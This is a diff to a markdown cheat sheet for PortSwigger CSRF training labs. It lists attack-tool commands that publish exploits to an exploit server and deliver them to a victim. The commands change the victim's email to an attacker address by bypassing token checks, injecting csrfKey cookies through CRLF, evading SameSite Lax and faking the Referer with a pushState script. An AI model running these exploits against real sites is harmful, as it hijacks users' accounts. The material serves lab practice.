@@ -1,10 +1,6 @@
 # CSRF
 
-Resend the sensitive request (e.g. change-email) in Burp Repeater, see which defence guards
-it, and follow that section. Each module publishes to the exploit server and delivers to the
-victim; the lab solves itself on delivery (`--no-deliver` only stores). Every flag is spelled
-out at its PortSwigger-lab default below; edit each that differs on the target.
-
+Resend the sensitive request in Burp Repeater, see which defence guards it, and follow that section. 
 ```
 request carries a csrf token  → (1) token
 only works same-site          → (2) samesite
@@ -20,17 +16,17 @@ Probe the token in Repeater, then pick the line that matches:
 python -m lib.csrf.form <lab-url> <exploit-url> --action /my-account/change-email --field email=attacker@evil-user.net
 # POST→GET drops the token check
 python -m lib.csrf.form <lab-url> <exploit-url> --action /my-account/change-email --field email=attacker@evil-user.net --method GET
-# token not tied to session: log in, paste a valid token read from your own /my-account
+# swapping in your own valid csrf token still succeeds
 python -m lib.csrf.form <lab-url> <exploit-url> --action /my-account/change-email --field email=attacker@evil-user.net --token-name csrf --token-value <valid-token>
-# token tied to a non-session cookie: paste a valid token + its csrfKey, set on the victim via CRLF injection
+# tampering the csrfKey cookie fails the request but keeps you logged in
 python -m lib.csrf.form <lab-url> <exploit-url> --action /my-account/change-email --field email=attacker@evil-user.net --token-name csrf --token-value <valid-token> --inject-name csrfKey --inject-value <valid-csrfKey> --inject-path /?search=test
-# token only checked against the csrf cookie (duplicated in cookie)
+# any csrf param is accepted as long as it equals the csrf cookie
 python -m lib.csrf.form <lab-url> <exploit-url> --action /my-account/change-email --field email=attacker@evil-user.net --token-name csrf --token-value fake --inject-name csrf --inject-value fake --inject-path /?search=test
 ```
 
 ## (2) samesite
 
-Read the session cookie's `SameSite` attribute:
+Read the session cookie's `SameSite` attribute in Repeater, then pick the line that matches:
 
 ```
 # Lax: a GET is accepted via _method=POST
@@ -41,11 +37,11 @@ python -m lib.csrf.client_redirect <lab-url> <exploit-url> --action /my-account/
 
 ## (3) referer
 
-Strip / tamper the `Referer` in Repeater:
+Strip / tamper the `Referer` in Repeater, then pick the line that matches:
 
 ```
 # accepted when Referer is absent
 python -m lib.csrf.form <lab-url> <exploit-url> --action /my-account/change-email --field email=attacker@evil-user.net --referrer no-referrer
-# accepted if Referer merely contains the domain (pushState puts the lab host in it)
+# accepted if Referer merely contains the domain
 python -m lib.csrf.form <lab-url> <exploit-url> --action /my-account/change-email --field email=attacker@evil-user.net --referrer unsafe-url --prefix '<script>history.pushState("", "", "/?<lab-host>")</script>'
 ```
